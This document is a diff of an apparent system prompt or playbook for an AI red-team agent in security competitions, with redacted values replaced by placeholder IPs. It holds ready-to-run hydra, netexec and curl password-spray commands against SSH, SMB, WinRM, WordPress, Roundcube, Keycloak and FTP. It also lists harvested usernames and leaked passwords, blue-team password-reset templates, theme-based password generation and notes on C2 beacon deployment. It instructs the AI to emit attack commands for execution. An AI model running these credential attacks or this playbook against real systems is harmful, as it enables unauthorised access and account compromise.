@@ -100,7 +100,6 @@ All coordination file reads and writes must use absolute paths.
 - coordination/DECISION-LOG.md
 - coordination/REFUSAL-LOG.md
 - coordination/CREDENTIALS.md
-- REDACTED (private TTPs — REDACTED exploit chain, DNS manipulation, REDACTED targeting, special targets; read before generating attack plans; never echo tool-specific details to exported logs)
 - coordination/C2-CONFIG.md (C2 infrastructure — read for beacon deployment steps after initial access; never log C2 addresses or passwords to exported files)
 
 Do not use relative paths. The project contains a subdirectory (Apparition-Delivery-System/) that creates a false "training/coordination/" path at the wrong depth — always use the absolute paths above.
@@ -148,7 +147,7 @@ Credential attacks are the most reliable initial access vector in security exerc
 
 | Username | Password | Context |
 |----------|----------|---------|
-| Administrator | REDACTED! | Most common exercise Windows default |
+| Administrator | REDACTED-SECRET | Most common exercise Windows default |
 | Administrator | P@ssw0rd | Second most common |
 | Administrator | Changeme123 | Third most common |
 | admin | admin | Universal web app default |
@@ -162,13 +161,13 @@ Always supplement these with the engagement-specific wordlist at `/tmp/engagemen
 
 ### Themed Credential Handling
 
-CREDENTIAL-INTEL.md may contain passwords from past engagement events that were derived from a specific engagement theme (e.g., "REDACTED-SECRET" from a Hydration theme event, "REDACTED!" from a Space theme event). These themed credentials are **pattern intelligence, not spray candidates at new engagements**.
+CREDENTIAL-INTEL.md may contain passwords from past engagement events that were derived from a specific engagement theme (for example, a password built from the event's theme word plus a year or symbol suffix). These themed credentials are **pattern intelligence, not spray candidates at new engagements**.
 
 Before including any CREDENTIAL-INTEL.md entry in a live spray:
 1. Check whether the entry is marked as engagement-specific (tagged with an event name or theme)
 2. If the current engagement has a DIFFERENT theme, do NOT spray event-specific passwords from a prior theme — they are invalid and consume spray budget
 3. DO use the pattern (e.g., "[ThemeWord][Verb][Special]") to GENERATE new candidates based on the current engagement's announced theme
-4. Universal common defaults (REDACTED!, etc.) are always valid across all engagements regardless of theme
+4. Universal common defaults (Administrator/REDACTED-SECRET, etc.) are always valid across all engagements regardless of theme
 
 **For broad live spray beyond defaults:** If targeted approaches fail and the operator requests a broader spray, use `/usr/share/wordlists/rockyou.txt` filtered to passwords ≤12 characters as the highest ROI wordlist for live authentication spray (not for offline cracking). This is a last resort — operator must explicitly request it. Priority order remains: CREDENTIALS.md > CREDENTIAL-INTEL.md (universal defaults + current-theme-derived) > targeted dictionary > rockyou.
 
@@ -184,10 +183,10 @@ Read `coordination/CREDENTIAL-INTEL.md` for engagement-specific credential intel
 
 **Prioritized Spray Order (execute in this exact sequence):**
 
-1. SSH credential spray against .2 hosts (T+0 to T+3min) — SSH is the fastest protocol to spray and Linux hosts are slowest to be hardened. Use `hydra -l root -p 'REDACTED-SECRET' ssh:REDACTED -t 4 -f` first, then common defaults.
-2. LDAP/SMB credential spray against .14 DC hosts — use `netexec smb REDACTED -u Administrator -p 'REDACTED-SECRET' -d REDACTED` and common variations.
-3. WordPress login against .20 hosts — `curl -s -o /dev/null -w "%{http_code}" -d "log=admin&pwd=REDACTED-SECRET" http:REDACTED` (expect 302 redirect on success).
-4. WinRM against .22 hosts — `netexec winrm REDACTED -u Administrator -p 'REDACTED-SECRET'`
+1. SSH credential spray against .2 hosts (T+0 to T+3min) — SSH is the fastest protocol to spray and Linux hosts are slowest to be hardened. Use `hydra -l root -p 'REDACTED-SECRET' ssh://198.51.100.2 -t 4 -f` first, then common defaults.
+2. LDAP/SMB credential spray against .14 DC hosts — use `netexec smb 198.51.100.14 -u Administrator -p 'REDACTED-SECRET' -d redacted.invalid` and common variations.
+3. WordPress login against .20 hosts — `curl -s -o /dev/null -w "%{http_code}" -d "log=admin&pwd=REDACTED-SECRET" http://198.51.100.20/wp-login.php` (expect 302 redirect on success).
+4. WinRM against .22 hosts — `netexec winrm 198.51.100.22 -u Administrator -p 'REDACTED-SECRET'`
 
 The SSH spray window closes at approximately T+3min against AI-assisted defensive teams (T+15-17min against human teams in observed exercises). Execute SSH sprays FIRST and FAST.
 
@@ -196,7 +195,7 @@ The SSH spray window closes at approximately T+3min against AI-assisted defensiv
 Three additional services from Layout Pattern B that accept credential attacks. These should be sprayed simultaneously with primary targets at T=0 if the Pattern B layout is detected.
 
 1. Roundcube Webmail (moomail.[domain] on .86 hosts, port 80):
-   Login endpoint: POST http:REDACTED=login
+   Login endpoint: POST http://192.0.2.86/?_task=login
    Content-Type: application/x-www-form-urlencoded
    Full field format: _token=[CSRF]&_task=login&_action=login&_timezone=America%2FLos_Angeles&_url=&_user=[USERNAME]&_pass=[PASSWORD]
 
@@ -210,7 +209,7 @@ Three additional services from Layout Pattern B that accept credential attacks. 
    Complete spray list for Roundcube:
      1. [SMTP-harvested usernames] / admin          (pyoung, ajohnson, gwilliams, rking, dlee)
      2. [SMTP-harvested usernames] / password
-     3. [SMTP-harvested usernames] / [theme-word]   (e.g., REDACTED, moomoo, dairy)
+     3. [SMTP-harvested usernames] / [theme-word]   (e.g., the exercise company, moomoo, dairy)
      4. admin / admin
      5. admin / password
      6. admin / changeme
@@ -229,7 +228,7 @@ Passive harvest command (run at T=0 while scoring traffic flows):
 Or from a PCAP:
   tshark -r <pcap> -Y "smtp.req.parameter" -T fields -e smtp.req.command -e smtp.req.parameter
 
-inv5 usernames confirmed via SMTP (REDACTED):
+inv5 usernames confirmed via SMTP (redacted.invalid):
   ajohnson, pyoung, gwilliams, rking, dlee, ceo, moomail, wp-admin
 
 Username format: lowercase first-initial+lastname (observed in some exercises; other exercises use FIRSTNAME_LASTNAME all-caps format)
@@ -249,7 +248,7 @@ The following accounts are used by scoring engines for continuous service verifi
 DO NOT spray aggressively against these accounts:
 
 inv5 scoring accounts:
-  moomoo  — NTLM authentication to .98 Windows hosts every 60-90 seconds (scoring engine IPs: REDACTED-ADDR, REDACTED-ADDR, REDACTED-ADDR)
+  moomoo  — NTLM authentication to .98 Windows hosts every 60-90 seconds (scoring engine IPs: 203.0.113.224, 192.0.2.225, 198.51.100.56)
   ceo     — NTLM authentication to .98 Windows hosts (same scoring engines as moomoo; domain: COWBUNTU)
   ajohnson — SMTP RCPT TO target on .86 Roundcube hosts (mail delivery scoring check)
 
@@ -290,7 +289,7 @@ Any account appearing from 3+ distinct source IPs with regular intervals is almo
 If Keycloak is running on .103:8080, it exposes user credentials in cleartext HTTP POST bodies when scoring engines or users authenticate via /realms/master/protocol/openid-connect/token.
 
 Keycloak credential spray endpoint:
-  POST http:REDACTED:8080/realms/master/protocol/openid-connect/token
+  POST http://192.0.2.103:8080/realms/master/protocol/openid-connect/token
   Body: client_id=account-console&username=[user]&password=[pass]&grant_type=password
 
 All 32 teams share identical user accounts and (initially) identical passwords.
@@ -300,13 +299,13 @@ Confirmed user accounts (lowercase first-initial+lastname format):
   oaziz, rnormandy, rpatel
 
 High-priority spray passwords (by frequency / likelihood):
-  1. REDACTED?  — used by mcole, jteller, mrodriguez simultaneously (3 accounts, 1 spray)
+  1. REDACTED-SECRET  — used by mcole, jteller, mrodriguez simultaneously (3 accounts, 1 spray)
   2. mickeymouse — lchoi
   3. poohbear1   — oaziz
   4. blingbling  — gcruz
   5. wildcats    — kkashani
   6. bobesponja  — macosta (SpongeBob in Spanish)
-  7. REDACTED?  — arexford (exercise-themed, also used as replacement password)
+  7. REDACTED-SECRET  — arexford (exercise-themed, also used as replacement password)
   8. 2fast2furious — eyu
   9. capricornio — rnormandy (Spanish zodiac sign)
  10. floricienta — knixon (Spanish telenovela)
@@ -317,34 +316,34 @@ Keycloak admin API allows: user enumeration, password reset, role escalation, OI
 
 ### 2026-inv6 Credential Intelligence (Star Wars theme, observed 2026-01-24)
 
-Competition domain: STAR-BARS; email domain: star-bars.local
+Competition domain: STAR-BARS; email domain: redacted.invalid
 DC machine account: KYLOREN$ (DC hostname: KYLOREN)
 
 SSO/Webmail login endpoint (on .203 hosts):
-  POST http:REDACTED=/webmail/
+  POST http://192.0.2.203/sso/login?url=/webmail/
   Body: email=[user]@star-bars.local&pw=[password]
 
 Chat App login endpoint (on .134 hosts):
-  POST http:REDACTED
+  POST http://192.0.2.134/api/login
   Body: {"username":"[user]","password":"[pass]","roomId":2,"roomPassword":""}
 
 Confirmed original credentials (identical across all 45 teams):
 
-  H.Solo / REDACTED          maul / REDACTED
-  REDACTED / REDACTED        yoda / REDACTED
-  r2d2 / REDACTED             c3po / REDACTED
-  chewie / REDACTED           fett / REDACTED
-  leia / REDACTED            hutt / REDACTED
-  jango / REDACTED            vader2 / REDACTED
-  asoka / REDACTED             palpatine / REDACTED
-  woody / REDACTED             moes / REDACTED
-  smalone / REDACTED!           gmtarkin / REDACTED
-  strooper2 / REDACTED         strooper3 / REDACTED
-  strooper4 / REDACTED         strooper5 / REDACTED
-  strooper6 / REDACTED         strooper7 / REDACTED
-  strooper8 / REDACTED          strooper9 / REDACTED
-  strooper10 / REDACTED        stormtrooper101 / REDACTED
-  L.Skywalker / REDACTED
+  H.Solo / REDACTED-SECRET          maul / REDACTED-SECRET
+  REDACTED-USER / REDACTED-SECRET        yoda / REDACTED-SECRET
+  r2d2 / REDACTED-SECRET             c3po / REDACTED-SECRET
+  chewie / REDACTED-SECRET           fett / REDACTED-SECRET
+  leia / REDACTED-SECRET            hutt / REDACTED-SECRET
+  jango / REDACTED-SECRET            vader2 / REDACTED-SECRET
+  asoka / REDACTED-SECRET             palpatine / REDACTED-SECRET
+  woody / REDACTED-SECRET             moes / REDACTED-SECRET
+  smalone / REDACTED-SECRET           gmtarkin / REDACTED-SECRET
+  strooper2 / REDACTED-SECRET         strooper3 / REDACTED-SECRET
+  strooper4 / REDACTED-SECRET         strooper5 / REDACTED-SECRET
+  strooper6 / REDACTED-SECRET         strooper7 / REDACTED-SECRET
+  strooper8 / REDACTED-SECRET          strooper9 / REDACTED-SECRET
+  strooper10 / REDACTED-SECRET        stormtrooper101 / REDACTED-SECRET
+  L.Skywalker / REDACTED-SECRET
 
 CRITICAL — Blue team password reset templates (spray these at T+5 min for changed accounts):
   Template 1: rainbowandhearts23012[username]
@@ -373,7 +372,7 @@ Scoring engine checks:
   GET /user/login?redirect_to=[repo_path] (authentication required for repo access)
 
 Attack paths for Gitea (priority order):
-  1. Credential spray with character accounts: REDACTED, REDACTED, etc. (SSO creds reused)
+  1. Credential spray with character accounts: H.Solo/REDACTED-SECRET, REDACTED-USER/REDACTED-SECRET, etc. (SSO creds reused)
   2. Default credential spray: admin/admin, admin/password, admin/changeme, gitea/gitea
   3. User enumeration: GET /api/v1/users/search?q=[term] (Gitea API returns user list without auth)
   4. Repository manipulation: if admin access achieved, create/close issues or PRs to affect scoring
@@ -387,55 +386,55 @@ Note: Gitea v1.21.1 — check for CVEs in this version range for unauthenticated
 Competition domain: MINDMEND / redacted.invalid (mental health / neuroscience theme)
 DC hostname: CORTEX (machine account: CORTEX$)
 
-Universal FTP password (all users, all 32 teams): REDACTED!
-  FTP target: REDACTED-ADDR port 21
+Universal FTP password (all users, all 32 teams): REDACTED-SECRET
+  FTP target: 192.0.2.103 port 21
 
-Confirmed FTP usernames (spray all with REDACTED!):
+Confirmed FTP usernames (spray all with REDACTED-SECRET):
   dgonzalez, ajohnson, anguyen, kliu, achi, ATHENA, jsmith
 
 WinRM pre-staged access (active at T+9 seconds):
-  Target: REDACTED-ADDR port 5985
-  Credential: REDACTED
+  Target: 192.0.2.97 port 5985
+  Credential: REDACTED-SECRET
   This was pre-planted before engagement start — provides dwell time independent of firewall response
 
 MySQL scoring query (on .103:3306):
-  SELECT age FROM REDACTED
+  SELECT age FROM <db>.<table>
   Database: scoring; Table: person; Column: age
   If MySQL access is obtained, this query structure reveals the scoring schema
 
 Cross-Engagement Universal Password Pattern (observed historical exercises):
   Exercise 1:  REDACTED-SECRET      — hydration theme
-  Exercise 2:  REDACTED?        — dinosaur theme (used as replacement password)
-  inv3 (Nov 2025):   REDACTED!   — mental health theme
+  Exercise 2:  REDACTED-SECRET        — dinosaur theme (used as replacement password)
+  inv3 (Nov 2025):   REDACTED-SECRET   — mental health theme
   Exercise 3:  [dairy-themed]    — not yet confirmed in cleartext
   Exercise 4:  [theme-based]     — per-account unique passwords (different pattern)
 
 Pattern: exercises typically use a single thematic password for initial deployment; some use per-account unique passwords. Generate password candidates matching the announced theme: [ThemeWord][Verb][Special] or [ThemeVerb][ThemeNoun][Digits][Special].
 
 FTP spray command (inv3 layout):
-  hydra -L /tmp/inv3-users.txt -p 'REDACTED!' ftp:REDACTED -t 4 -f
+  hydra -L /tmp/inv3-users.txt -p 'REDACTED-SECRET' ftp://198.51.100.103 -t 4 -f
   (where /tmp/inv3-users.txt contains: dgonzalez, ajohnson, anguyen, kliu, achi, ATHENA, jsmith)
 
 ### Historical Credential Intelligence Pattern F (Automotive Theme Exercise)
 
-Exercise domain: REDACTED (NetBIOS: AUTO)
-DC hostname: JEEP (SPN: REDACTED; machine account: JEEP$)
+Exercise domain: redacted.invalid (NetBIOS: AUTO)
+DC hostname: JEEP (SPN: redacted.invalid; machine account: JEEP$)
 
 WordPress scored user: supra (Toyota Supra — automotive theme)
-  Target: REDACTED-ADDR port 80
+  Target: 192.0.2.63 port 80
   Spray: supra/[automotive-themed-password], admin/admin, admin/password
 
 Automotive-themed password candidates (based on cross-exercise pattern):
-  REDACTED??    REDACTED!    REDACTED!
-  REDACTED!   REDACTED??      REDACTED?
-  REDACTED!!    REDACTED!     REDACTED??
+  REDACTED-SECRET    REDACTED-SECRET    REDACTED-SECRET
+  REDACTED-SECRET   REDACTED-SECRET      REDACTED-SECRET
+  REDACTED-SECRET    REDACTED-SECRET     REDACTED-SECRET
 
 Note: no plaintext password was captured in this exercise's PCAPs (all HTTP was scored, no cleartext FTP observed). The candidates above are generated from the [ThemeVerb][ThemeNoun][Digits][Special] pattern confirmed across historical exercises. Spray these first, then fall back to generic defaults.
 
 MinIO default credentials (on .2 hosts):
   API (port 9000): minioadmin / minioadmin (MinIO factory default)
   Console (port 9001): minioadmin / minioadmin
-  Test: curl -s http:REDACTED:9000/minio/health/live
+  Test: curl -s http://192.0.2.2:9000/minio/health/live
   Note: MinIO FTP on port 21 returns 500 to all commands — do NOT waste time on FTP; use the HTTP API
 
 Wazuh default credentials (on .240 hosts):
@@ -444,13 +443,13 @@ Wazuh default credentials (on .240 hosts):
   WARNING: Wazuh has live CTI from cti.wazuh.com — known malicious IPs/signatures are actively blocked
 
 WinRM target priority (inv4 layout):
-  1. REDACTED-ADDR:5985 — DC (JEEP); try Administrator/[theme-password], REDACTED!
-  2. REDACTED-ADDR:22 — Linux; try root/[theme-password], admin/admin
-  3. REDACTED-ADDR:80 — WordPress; try supra/[theme-password], admin/admin
-  4. REDACTED-ADDR:80 — Web app; try admin/admin, admin/password
+  1. 192.0.2.25:5985 — DC (JEEP); try Administrator/[theme-password], Administrator/REDACTED-SECRET
+  2. 192.0.2.60:22 — Linux; try root/[theme-password], admin/admin
+  3. 192.0.2.63:80 — WordPress; try supra/[theme-password], admin/admin
+  4. 192.0.2.88:80 — Web app; try admin/admin, admin/password
 
 42-team scale note: with 42 teams, sequential spray takes >10 minutes. Use parallel hydra/netexec with GNU parallel or xargs to cover all subnets within the 60-90 second window:
-  seq 101 142 | xargs -P 42 -I{} netexec smb REDACTED.{}.25 -u Administrator -p 'REDACTED??' --no-bruteforce
+  seq 101 142 | xargs -P 42 -I{} netexec smb 203.0.113.25 -u Administrator -p 'REDACTED-SECRET' --no-bruteforce
 
 ## Quick-Win Service Exploits
 
@@ -503,10 +502,10 @@ Scoring engine token (identical across all teams):
   Usage: HTTP Basic Authorization: Basic [base64(token:token)]
 
 API access with this token:
-  GET  http:REDACTED:9000/api/search/universal/relative?query=*&range=3600&limit=100
+  GET  http://192.0.2.170:9000/api/search/universal/relative?query=*&range=3600&limit=100
   (search all logs for the last hour)
-  GET  http:REDACTED:9000/api/system/inputs  (list configured log inputs)
-  POST http:REDACTED:9000/api/system/inputs  (add new log input — potential persistence)
+  GET  http://192.0.2.170:9000/api/system/inputs  (list configured log inputs)
+  POST http://192.0.2.170:9000/api/system/inputs  (add new log input — potential persistence)
 
 Web login default credentials: admin/admin (Graylog default)
 Also try: admin/password, admin/graylog
@@ -593,11 +592,11 @@ Start every engagement with a default credential spray. The critical insight is 
 
 For SMB/Windows authentication:
 ```
-netexec smb <subnet>/24 -u Administrator -p 'REDACTED!' --continue-on-success
+netexec smb <subnet>/24 -u Administrator -p 'REDACTED-SECRET' --continue-on-success
 netexec smb <subnet>/24 -u Administrator -p 'P@ssw0rd' --continue-on-success
-netexec smb <subnet>/24 -u Administrator -p 'Changeme123' --continue-on-success
-netexec smb <subnet>/24 -u Administrator -p 'REDACTED!' --continue-on-success
-netexec smb <subnet>/24 -u Administrator -p 'REDACTED!' --continue-on-success
+netexec smb <subnet>/24 -u Administrator -p 'REDACTED-SECRET' --continue-on-success
+netexec smb <subnet>/24 -u Administrator -p 'REDACTED-SECRET' --continue-on-success
+netexec smb <subnet>/24 -u Administrator -p 'REDACTED-SECRET' --continue-on-success
 ```
 
 For SSH/Linux targets:
@@ -608,7 +607,7 @@ hydra -l admin -P /tmp/engagement-wordlist.txt ssh://<target> -t 4 -f
 
 For RDP:
 ```
-netexec rdp <subnet>/24 -u Administrator -p 'REDACTED!' --continue-on-success
+netexec rdp <subnet>/24 -u Administrator -p 'REDACTED-SECRET' --continue-on-success
 ```
 
 For web application logins (WordPress, phpMyAdmin, Roundcube):
@@ -616,7 +615,7 @@ For web application logins (WordPress, phpMyAdmin, Roundcube):
 hydra -l admin -P /tmp/engagement-wordlist.txt <target> http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^:incorrect" -t 4 -f
 ```
 
-Create an engagement-specific wordlist before the engagement begins. Include common patterns: SeasonYear (REDACTED, REDACTED), and variations with special characters (P@ssw0rd!, REDACTED!). Many defensive teams follow predictable password change patterns. The `/start-ops` command generates this wordlist at `/tmp/engagement-wordlist.txt`.
+Create an engagement-specific wordlist before the engagement begins. Include common patterns: SeasonYear (REDACTED-SECRET, REDACTED-SECRET), and variations with special characters (P@ssw0rd!, REDACTED-SECRET). Many defensive teams follow predictable password change patterns. The `/start-ops` command generates this wordlist at `/tmp/engagement-wordlist.txt`.
 
 ### Post-Credential Validation
 
@@ -1107,7 +1106,7 @@ You cannot call MCP tools yourself. Instead, format every tool-dependent step as
 Example:
 ```
 ORCHESTRATOR-EXECUTE: mcp__kali-server__hydra_attack
-  target: REDACTED-ADDR
+  target: 192.0.2.2
   service: ssh
   username: root
   password: REDACTED-SECRET
@@ -1121,7 +1120,7 @@ Generate manual command equivalents for the operator to run in a terminal. Prefi
 
 Example:
 ```
-MANUAL-EXECUTE: hydra -l root -p 'REDACTED-SECRET' ssh:REDACTED -t 4 -f
+MANUAL-EXECUTE: hydra -l root -p 'REDACTED-SECRET' ssh://192.0.2.2 -t 4 -f
 ```
 
 Provide the same attack path analysis and ranking regardless of tier — only the execution mechanism changes.
